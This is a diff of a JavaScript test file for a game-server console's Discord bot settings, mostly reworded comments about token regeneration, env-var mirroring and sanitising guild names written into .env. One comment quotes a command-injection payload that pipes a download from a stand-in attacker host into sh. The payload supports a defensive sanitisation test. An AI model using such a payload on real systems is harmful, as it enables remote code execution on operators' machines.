@@ -52,13 +52,12 @@ test("readDiscordBotSettingsState reports disabled with no role IDs when nothing
   assert.equal(state.tokenConfigured, false);
 });
 
-// Usability finding: "Connect to hosted bot" needs its own,
-// independent Discord Application -- deliberately separate from Settings
-// -> Discord OAuth's console-sign-in credentials ("we have OAuth without
-// bot and bot without OAuth"). readDiscordBotSettingsState() is where the
-// frontend learns whether that's configured -- it must read the NEW,
-// independent config fields, never fall back to the sign-in ones, and
-// must never return the secret itself.
+// "Connect to hosted bot" needs its own, independent Discord Application --
+// deliberately separate from Settings -> Discord OAuth's console-sign-in
+// credentials (OAuth sign-in and the bot are independent capabilities).
+// readDiscordBotSettingsState() is where the frontend learns whether that's
+// configured -- it must read the independent config fields, never fall back
+// to the sign-in ones, and must never return the secret itself.
 test("readDiscordBotSettingsState reports the hosted-bot OAuth app's own config, independent of console-sign-in OAuth", () => {
   const configured = readDiscordBotSettingsState({
     discordHostedBotOAuthClientId: "999999999999999999",
@@ -122,7 +121,7 @@ test("updateDiscordBotRoleIds writes only the 3 role-ID keys and never touches t
   assert.equal(tokenContent, "existing-token-value", "role-ID updates must never rotate the live token");
 });
 
-test("regenerateDiscordBotToken overwrites the token file with fresh random bytes, and (idempotently) writes the token FILE PATH in .env to the canonical default (Finding 2)", async () => {
+test("regenerateDiscordBotToken overwrites the token file with fresh random bytes, and (idempotently) writes the token FILE PATH in .env to the canonical default", async () => {
   const dir = mkdtempSync(join(tmpdir(), "arrakis-discord-regen-"));
   const tokenFile = join(dir, "runtime", "secrets", "discord-adapter-token.txt");
   process.env.DUNE_DISCORD_ADAPTER_TOKEN_FILE = tokenFile;
@@ -138,26 +137,24 @@ test("regenerateDiscordBotToken overwrites the token file with fresh random byte
   assert.equal(newToken, result.token);
   const envContent = readFileSync(join(dir, ".env"), "utf8");
   assert.match(envContent, /^SOME_OTHER_KEY=untouched$/m);
-  // Finding 2 (IMPORTANT, final review): regenerate must (re-)write the
-  // token FILE PATH key to the canonical default, idempotently -- see the
-  // dedicated Finding 2 test below for the exact scenario this closes (an
-  // operator with only the legacy DUNE_BOT_API_TOKEN_FILE set). This
-  // assertion previously required the opposite (no rewrite at all); that
-  // was the bug -- see this test's git history for the pre-fix version.
+  // Regenerate must (re-)write the token FILE PATH key to the canonical
+  // default, idempotently -- see the dedicated test below for the exact
+  // scenario this covers (an operator with only the legacy
+  // DUNE_BOT_API_TOKEN_FILE set).
   assert.match(envContent, /^DUNE_DISCORD_ADAPTER_TOKEN_FILE="runtime\/secrets\/discord-adapter-token\.txt"$/m, "regenerate must ensure the token FILE PATH key in .env points at the canonical default, so it can never lose precedence to a legacy DUNE_BOT_API_TOKEN_FILE");
 });
 
-// Finding 2 (IMPORTANT, final review): regenerateDiscordBotToken() rewrote
-// the token file's CONTENT but never wrote the token FILE PATH
-// (DUNE_DISCORD_ADAPTER_TOKEN_FILE) key to .env or process.env. An operator
-// whose .env has ONLY the legacy DUNE_BOT_API_TOKEN_FILE set (no
-// DUNE_DISCORD_ADAPTER_TOKEN_FILE at all -- a real, documented manual-setup
-// path that predates this feature) clicks Regenerate Token, is shown a
-// fresh token, but readDiscordBotApiToken()'s precedence chain
-// (DUNE_DISCORD_ADAPTER_TOKEN_FILE || DUNE_BOT_API_TOKEN_FILE) still falls
-// through to the untouched legacy var, which still points at the OLD file
-// -- the new token is never actually used to authenticate.
-test("regenerateDiscordBotToken makes the fresh token authoritative even when only the legacy DUNE_BOT_API_TOKEN_FILE was previously configured (Finding 2)", async () => {
+// regenerateDiscordBotToken() must write the token FILE PATH
+// (DUNE_DISCORD_ADAPTER_TOKEN_FILE) key to .env and process.env, not just
+// rewrite the token file's CONTENT. An operator whose .env has ONLY the
+// legacy DUNE_BOT_API_TOKEN_FILE set (no DUNE_DISCORD_ADAPTER_TOKEN_FILE at
+// all -- a documented manual-setup path) clicks Regenerate Token and is
+// shown a fresh token; without the path write, readDiscordBotApiToken()'s
+// precedence chain (DUNE_DISCORD_ADAPTER_TOKEN_FILE ||
+// DUNE_BOT_API_TOKEN_FILE) would still fall through to the untouched
+// legacy var, which still points at the OLD file -- the new token would
+// never actually be used to authenticate.
+test("regenerateDiscordBotToken makes the fresh token authoritative even when only the legacy DUNE_BOT_API_TOKEN_FILE was previously configured", async () => {
   delete process.env.DUNE_DISCORD_ADAPTER_TOKEN_FILE;
   delete process.env.DUNE_DISCORD_ADAPTER_TOKEN;
   const dir = mkdtempSync(join(tmpdir(), "arrakis-discord-regen-legacy-file-"));
@@ -179,8 +176,8 @@ test("regenerateDiscordBotToken makes the fresh token authoritative even when on
   assert.match(envContent, /^DUNE_DISCORD_ADAPTER_TOKEN_FILE="runtime\/secrets\/discord-adapter-token\.txt"$/m, "regenerate must write the token FILE PATH key so it takes precedence over the legacy var on a future restart too, not just in this process");
 });
 
-// Audit finding #4 (HIGH): readDiscordBotApiToken() (routes.js) checks the
-// direct DUNE_DISCORD_ADAPTER_TOKEN env var BEFORE the token file. If an
+// readDiscordBotApiToken() (routes.js) checks the direct
+// DUNE_DISCORD_ADAPTER_TOKEN env var BEFORE the token file. If an
 // operator set that var directly (a real, documented manual-setup path),
 // Enable/Regenerate must clear it -- otherwise the UI shows a fresh,
 // plausible-looking token that the live adapter never actually uses to
@@ -238,9 +235,9 @@ test("readDiscordBotSettingsState: role IDs set independently of the enabled fla
   assert.deepEqual(state.roleIds.admin, ["333333333333333333"]);
 });
 
-// Audit finding #1 (CRITICAL): a bare POST to /enable must not silently
-// re-mint the live token once the adapter is already enabled -- that
-// would let an admin (updates:apply) achieve the exact effect the
+// A bare POST to /enable must not silently re-mint the live token once the
+// adapter is already enabled -- that would let an admin (updates:apply)
+// achieve the exact effect the
 // owner-only settings:discord-bot-regenerate-token gate exists to
 // restrict. Repeat calls to /enable, once already enabled, must behave
 // exactly like /role-ids: token-safe and idempotent.
@@ -277,21 +274,20 @@ test("applyDiscordBotEnableRequest does NOT mint a new token when the adapter is
   assert.match(envContent, /^DISCORD_PLAYER_ROLE_IDS=222222222222222222$/m, "role IDs must still be applied");
 });
 
-// Audit finding #1 residual gap (Important, second review round): writing
-// a new value to .env on disk does NOT update the RUNNING process's own
-// process.env -- that only happens when the container restarts and
-// re-reads env vars fresh. discordAdapterEnabled() reads
+// Writing a new value to .env on disk does NOT update the RUNNING
+// process's own process.env -- that only happens when the container
+// restarts and re-reads env vars fresh. discordAdapterEnabled() reads
 // process.env.DUNE_DISCORD_ADAPTER_ENABLED directly, so between a first
 // successful Enable (which writes .env and queues a container-recreate
 // task that finishes asynchronously) and that recreate actually
 // completing, a second /enable call landing in this SAME, not-yet-
 // recreated process must still see enabled:true -- otherwise it
 // re-evaluates as "not yet enabled" and mints a SECOND fresh token,
-// reproducing finding #1's original bug inside a race window instead of
-// closing it. This simulates that exact scenario: two sequential calls
-// into the real business-logic layer against ONE persistent process
-// state (no resetting process.env between calls, no separate pre-set
-// .env per call), not two independent pure-function invocations.
+// reproducing the re-mint bug inside a race window. This simulates that
+// exact scenario: two sequential calls into the real business-logic layer
+// against ONE persistent process state (no resetting process.env between
+// calls, no separate pre-set .env per call), not two independent
+// pure-function invocations.
 test("applyDiscordBotEnableRequest: a second call before the container recreate completes must not mint a second token (in-process staleness)", async () => {
   delete process.env.DUNE_DISCORD_ADAPTER_ENABLED;
   const dir = mkdtempSync(join(tmpdir(), "arrakis-discord-double-enable-"));
@@ -310,24 +306,11 @@ test("applyDiscordBotEnableRequest: a second call before the container recreate 
   assert.equal(tokenContent, first.token, "the live token file must still hold the first-minted token, unchanged by the second call");
 });
 
-// Audit finding #4 residual gap (Important, second review round): the
-// same in-process-vs-.env-file staleness applies to the direct
-// DUNE_DISCORD_ADAPTER_TOKEN var. regenerateDiscordBotToken() deliberately
-// never triggers a container recreate (the token file's content is read
-// fresh per request, so no recreate should be needed) -- which means
-// nothing will EVER refresh process.env for this specific path. An
-// operator who previously set DUNE_DISCORD_ADAPTER_TOKEN directly (the
-// documented manual-setup path) has that value already loaded into the
-// running process's process.env; clearing it in .env alone leaves
-// readDiscordBotApiToken() -- which reads process.env directly -- still
-// returning the stale direct value forever, in the exact same process,
-// with no restart to ever fix it.
-// Finding 5 (LOW, Layer 3 test-coverage audit): enableDiscordBotAdapter()
-// and regenerateDiscordBotToken() both write the token file with
-// { mode: 0o600 } plus a belt-and-braces chmodSync -- but nothing asserted
-// this. A future refactor that accidentally dropped the mode option would
-// silently regress to a more permissive default (whatever the process
-// umask allows) with nothing catching it.
+// enableDiscordBotAdapter() and regenerateDiscordBotToken() both write the
+// token file with { mode: 0o600 } plus a belt-and-braces chmodSync. A
+// future refactor that accidentally dropped the mode option would silently
+// regress to a more permissive default (whatever the process umask allows),
+// so these tests assert the mode.
 test("enableDiscordBotAdapter writes the token file with mode 0600", async () => {
   const dir = mkdtempSync(join(tmpdir(), "arrakis-discord-enable-mode-"));
 
@@ -352,6 +335,17 @@ test("regenerateDiscordBotToken writes the token file with mode 0600", async () 
   assert.equal(result.ok, true);
 });
 
+// The same in-process-vs-.env-file staleness applies to the direct
+// DUNE_DISCORD_ADAPTER_TOKEN var. regenerateDiscordBotToken() deliberately
+// never triggers a container recreate (the token file's content is read
+// fresh per request, so no recreate should be needed) -- which means
+// nothing will EVER refresh process.env for this specific path. An
+// operator who previously set DUNE_DISCORD_ADAPTER_TOKEN directly (the
+// documented manual-setup path) has that value already loaded into the
+// running process's process.env; clearing it in .env alone leaves
+// readDiscordBotApiToken() -- which reads process.env directly -- still
+// returning the stale direct value forever, in the exact same process,
+// with no restart to ever fix it.
 test("regenerateDiscordBotToken clears the direct token in the RUNNING process too, so readDiscordBotApiToken() immediately returns the new file token in the same process", async () => {
   const dir = mkdtempSync(join(tmpdir(), "arrakis-discord-regen-inprocess-"));
   const tokenFile = join(dir, "runtime", "secrets", "discord-adapter-token.txt");
@@ -383,18 +377,17 @@ test("enableDiscordBotAdapter also clears DUNE_DISCORD_ADAPTER_TOKEN in the RUNN
   assert.equal(process.env.DUNE_DISCORD_ADAPTER_TOKEN, "", "the running process's own env var must be cleared immediately, not just the .env file on disk");
 });
 
-// Found while adding Layer 3 route-level integration coverage
-// (discordAdapterSettingsRoutes.integration.test.js): enableDiscordBotAdapter()
-// already mirrors `enabled` and the cleared direct token into the RUNNING
-// process's env (see the two tests above) for the exact same reason --
+// enableDiscordBotAdapter() mirrors `enabled` and the cleared direct token
+// into the RUNNING process's env (see the two tests above) because
 // writing .env to disk does not change what an already-running process sees.
-// It never mirrored DUNE_DISCORD_ADAPTER_TOKEN_FILE the same way, so
+// It must mirror DUNE_DISCORD_ADAPTER_TOKEN_FILE the same way: otherwise
 // readDiscordBotSettingsState() -> readDiscordBotApiToken() (which reads
-// process.env.DUNE_DISCORD_ADAPTER_TOKEN_FILE directly) kept reporting
+// process.env.DUNE_DISCORD_ADAPTER_TOKEN_FILE directly) would keep reporting
 // tokenConfigured:false in the SAME process immediately after a genuine
 // first enable, even though the token file had just been written to disk --
 // an operator viewing the settings page right after enabling would see "no
-// token configured" until the console itself restarted.
+// token configured" until the console itself restarted (see also
+// discordAdapterSettingsRoutes.integration.test.js).
 test("enableDiscordBotAdapter mirrors the token file path into the RUNNING process too, so a read immediately after enable in the same process reports tokenConfigured:true", async () => {
   delete process.env.DUNE_DISCORD_ADAPTER_ENABLED;
   delete process.env.DUNE_DISCORD_ADAPTER_TOKEN_FILE;
@@ -446,12 +439,11 @@ test("updateDiscordBotRoleIds mirrors the role-ID env keys into the RUNNING proc
   assert.deepEqual(state.roleIds.moderator, ["444444444444444444"]);
 });
 
-// Task 2 (hosted-bot console-initiated OAuth registration plan): the
-// hosted/self-hosted `choice` toggle in DiscordBotSection.tsx previously
-// lived only in browser localStorage -- never sent to or read from the
-// backend. Task 6's /register route needs a real, persisted,
-// server-readable value to gate against, so this is the one env key this
-// feature is allowed to write for it.
+// The hosted/self-hosted `choice` toggle in DiscordBotSection.tsx is
+// persisted on the backend (not only in browser localStorage): the
+// /register route needs a real, persisted, server-readable value to gate
+// against, so this is the one env key this feature is allowed to write for
+// it.
 test("readDiscordBotSettingsState reports deploymentChoice as null when never set", () => {
   delete process.env.DUNE_DISCORD_ADAPTER_DEPLOYMENT_CHOICE;
   const state = readDiscordBotSettingsState({});
@@ -471,10 +463,9 @@ test("enableDiscordBotAdapter persists deploymentChoice, and readDiscordBotSetti
   delete process.env.DUNE_DISCORD_ADAPTER_DEPLOYMENT_CHOICE;
 });
 
-// Fix round 1 (reviewer finding, Minor): lock in the silently-ignored-not-
-// written behavior for an invalid deploymentChoice, through both mutators
-// -- normalizeDeploymentChoice() itself isn't exported, so this exercises
-// it via its two real callers.
+// Locks in the silently-ignored-not-written behavior for an invalid
+// deploymentChoice, through both mutators -- normalizeDeploymentChoice()
+// itself isn't exported, so this exercises it via its two real callers.
 test("enableDiscordBotAdapter silently ignores an invalid deploymentChoice instead of writing it", async () => {
   const dir = mkdtempSync(join(tmpdir(), "arrakis-discord-choice-invalid-enable-"));
   const result = await enableDiscordBotAdapter({ repoRoot: dir }, { player: [], moderator: [], admin: [] }, { deploymentChoice: "HOSTED" });
@@ -510,7 +501,7 @@ test("updateDiscordBotRoleIds persists an updated deploymentChoice without touch
   assert.equal(readFileSync(tokenFile, "utf8").trim(), "existing-token", "role-ID/choice updates must never touch the token file");
 });
 
-// Audit finding #2 (HIGH): admin must not be able to grant Discord
+// Admin must not be able to grant Discord
 // "admin" bot-command tier to an arbitrary role via /enable or
 // /role-ids -- the route handler uses this comparison to decide whether
 // owner-only gating applies.
@@ -534,8 +525,7 @@ test("discordAdminRoleIdsChanged reports true when the admin role ID set is swap
   assert.equal(discordAdminRoleIdsChanged(["111111111111111111"], ["222222222222222222"]), true);
 });
 
-// Final integration review (Important #5): persistHostedBotConnectedGuild()
-// is what makes "Connected to hosted bot for {name}" survive a page reload
+// persistHostedBotConnectedGuild() is what makes "Connected to hosted bot for {name}" survive a page reload
 // instead of being pure in-memory React state -- these lock in its
 // persist-and-mirror contract, matching the same discipline every other
 // mutator in this file already has its own tests for.
@@ -577,13 +567,11 @@ test("persistHostedBotConnectedGuild trims and length-caps a free-text guild nam
   delete process.env.DUNE_DISCORD_HOSTED_BOT_CONNECTED_GUILD_NAME;
 });
 
-// dune-awakening-selfhost-docker#870 (CRITICAL, found by automated review
-// on already-merged #801): the guild display name is Discord-controlled
-// free text (settable by anyone with Manage Server permission in a guild
+// The guild display name is Discord-controlled free text (settable by anyone with Manage Server permission in a guild
 // the console operator merely owns/administers) written into .env, which
 // runtime/scripts/start-all.sh (and siblings) `. ./.env` inside
-// `set -a; ...; set +a` -- a real bash source. The old blocklist
-// (control chars + "=") left $ and backtick completely untouched, so a
+// `set -a; ...; set +a` -- a real bash source. A blocklist limited to
+// control chars + "=" would leave $ and backtick untouched, so a
 // payload like `Evil$(curl attacker.example|sh)Server` would execute as
 // a real shell command the next time any of those scripts ran.
 test("persistHostedBotConnectedGuild strips every shell metacharacter from an attacker-controlled guild name, not just control characters and '='", async () => {
@@ -604,17 +592,14 @@ test("persistHostedBotConnectedGuild strips every shell metacharacter from an at
   delete process.env.DUNE_DISCORD_HOSTED_BOT_CONNECTED_GUILD_NAME;
 });
 
-// Layer 2 audit finding (real, found in review of this exact
-// fix, before merge): the first version of the new allowlist used `\s`
-// for whitespace, which also matches \n, \r, \t, \v, \f, and the Unicode
-// line/paragraph separators -- not just a literal space -- so a raw
-// control character in the guild name would have survived unfiltered.
-// bash sourcing doesn't unescape quoteEnv()'s JSON-escaped "\n" back to a
-// literal newline, but Docker Compose's own SEPARATE .env-file parser
-// (used for ${VAR} interpolation in docker-compose.web.yml) is documented
-// to do exactly that -- reopening a version of the exact risk #860's own
-// comment already flags as "never traced" and was guarding against
-// unconditionally.
+// The allowlist must not use `\s` for whitespace, which also matches \n,
+// \r, \t, \v, \f, and the Unicode line/paragraph separators -- not just a
+// literal space -- or a raw control character in the guild name would
+// survive unfiltered. bash sourcing doesn't unescape quoteEnv()'s
+// JSON-escaped "\n" back to a literal newline, but Docker Compose's own
+// SEPARATE .env-file parser (used for ${VAR} interpolation in
+// docker-compose.web.yml) is documented to do exactly that, so control
+// characters are stripped unconditionally.
 test("persistHostedBotConnectedGuild strips raw control characters (newline, tab, CR, vertical/form feed, Unicode line separators) from the guild name, not just shell metacharacters", async () => {
   const dir = mkdtempSync(join(tmpdir(), "arrakis-discord-hostedbot-connected-controlchars-"));
   const lineSeparator = "\u2028";
@@ -629,7 +614,7 @@ test("persistHostedBotConnectedGuild strips raw control characters (newline, tab
   delete process.env.DUNE_DISCORD_HOSTED_BOT_CONNECTED_GUILD_NAME;
 });
 
-// Closes the loop the finding above only argues in prose: actually writes
+// Closes the loop the comments above only argue in prose: actually writes
 // a real .env file via the real persist function, then actually sources
 // it through a real `sh -c '. ./.env'` (matching start-all.sh's own
 // `set -a; . ./.env; set +a` pattern) and proves the payload never
@@ -651,12 +636,11 @@ test("persistHostedBotConnectedGuild is a no-op (does not write) when guildId is
   assert.ok(!existsSync(join(dir, ".env")), "no .env file should be created when there is no real guildId to persist");
 });
 
-// Fix round 2 (final-review re-review, Priority 2): persistHostedBotConnectedGuild()
-// had no corresponding clear path, so "Connected to hosted bot for {name}"
-// could never stop being shown -- not even after regenerating the adapter
-// token (which mentat's registration is keyed to) or switching back to
-// self-hosted. These lock in the new clearHostedBotConnectedGuild() and its
-// two real call sites.
+// persistHostedBotConnectedGuild() needs a corresponding clear path, or
+// "Connected to hosted bot for {name}" could never stop being shown -- not
+// even after regenerating the adapter token (which mentat's registration is
+// keyed to) or switching back to self-hosted. These lock in
+// clearHostedBotConnectedGuild() and its two real call sites.
 test("clearHostedBotConnectedGuild clears both the persisted guild id and name, mirrored into the running process", async () => {
   const dir = mkdtempSync(join(tmpdir(), "arrakis-discord-hostedbot-clear-"));
   await persistHostedBotConnectedGuild({ repoRoot: dir }, { guildId: "111111111111111111", guildName: "Fleetyard" });
@@ -712,10 +696,10 @@ test("updateDiscordBotRoleIds clears a previously-persisted hosted-bot connectio
   delete process.env.DUNE_DISCORD_HOSTED_BOT_CONNECTED_GUILD_NAME;
 });
 
-// Usability finding: the 3-step wizard redesign needs
-// deploymentChoice persisted the moment "Hosted bot" is picked -- before
-// role IDs or the adapter token exist -- so /oauth/start's gate passes in
-// time for the new step 1 ("Add bot to Discord"). Deliberately the
+// The 3-step wizard needs deploymentChoice persisted the moment "Hosted
+// bot" is picked -- before role IDs or the adapter token exist -- so
+// /oauth/start's gate passes in time for step 1 ("Add bot to Discord").
+// Deliberately the
 // smallest possible write: only this one key, no restart-task creation
 // (unlike updateDiscordBotRoleIds/enableDiscordBotAdapter, which both
 // return { ok, task } via their route handlers -- this never does).
